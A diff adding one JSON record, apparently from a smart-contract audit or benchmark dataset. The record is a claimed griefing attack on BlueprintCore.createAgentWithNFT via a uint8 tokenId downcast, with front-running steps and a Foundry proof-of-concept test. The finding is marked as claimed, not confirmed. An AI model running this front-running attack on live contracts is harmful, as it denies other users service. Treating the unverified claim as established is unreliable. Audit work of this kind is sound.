@@ -1,0 +1,40 @@
+{
+ "report_id": "9105",
+ "claimed_severity": "Medium",
+ "title": "Unsafe uint256 to uint8 downcast of tokenId in BlueprintCore.createAgent allows griefing of NFT-based agent creation",
+ "target_contracts": [
+  "BlueprintCore"
+ ],
+ "target_functions": [
+  "createAgent",
+  "createAgentWithNFT"
+ ],
+ "preconditions": [
+  "nftContractAddress is set to a valid ERC721 contract",
+  "Attacker owns an NFT with token ID X where X < 256",
+  "Victim owns an NFT with token ID X + 256*k for some k >= 1",
+  "Victim attempts to call createAgentWithNFT with their token ID",
+  "Attacker can front-run the victim's transaction"
+ ],
+ "attacker_capabilities": [
+  "Owns an NFT with a low token ID (X < 256)",
+  "Can front-run the victim's transaction in the mempool"
+ ],
+ "attack_steps": [
+  "Attacker calls createAgentWithNFT(projectId1, base64Proposal, privateWorkerAddress, serverURL, X) with their NFT token ID X",
+  "createAgent sets nftTokenIdMap[X] = Status.Pickup",
+  "Victim calls createAgentWithNFT(projectId2, base64Proposal, privateWorkerAddress, serverURL, X + 256)",
+  "Due to the claimed uint8 downcast, nftTokenIdMap[X + 256] resolves to nftTokenIdMap[X], which is Status.Pickup",
+  "The require(nftTokenIdMap[tokenId] != Status.Pickup, \"NFT token id already used\") check reverts, blocking the victim"
+ ],
+ "claimed_impact": "Any NFT holder whose token ID is greater than 255 can be permanently blocked from creating an agent if an attacker owns an NFT with a colliding low-8-bit token ID, causing griefing/DoS and potential loss of gas and opportunity.",
+ "impact_type": "dos",
+ "has_coded_poc": true,
+ "coded_poc": "// SPDX-License-Identifier: MIT\npragma solidity ^0.8.26;\n\nimport {BlueprintTest} from \"./BlueprintV5.t.sol\";\nimport {MockERC721} from \"./MockERC721.sol\";\n\ncontract DowncastPoC is BlueprintTest {\n    function testDowncastGriefing() public {\n        MockERC721 nft = new MockERC721();\n        blueprint.setNFTContractAddress(address(nft));\n\n        address attacker = address(0xA11CE);\n        address victim = address(0xB0B);\n        nft.mint(attacker, 1);\n        nft.mint(victim, 257); // 1 + 256\n\n        bytes32 attackerProject = keccak256(\"attackerProject\");\n        vm.prank(attacker);\n        blueprint.createAgentWithNFT(attackerProject, \"proposal\", address(0), \"url\", 1);\n\n        bytes32 victimProject = keccak256(\"victimProject\");\n        vm.prank(victim);\n        vm.expectRevert(\"NFT token id already used\");\n        blueprint.createAgentWithNFT(victimProject, \"proposal\", address(0), \"url\", 257);\n    }\n}",
+ "report_functions": [
+  "checkNFTOwnership",
+  "createAgent",
+  "createAgentWithNFT",
+  "setNFTContractAddress"
+ ]
+}
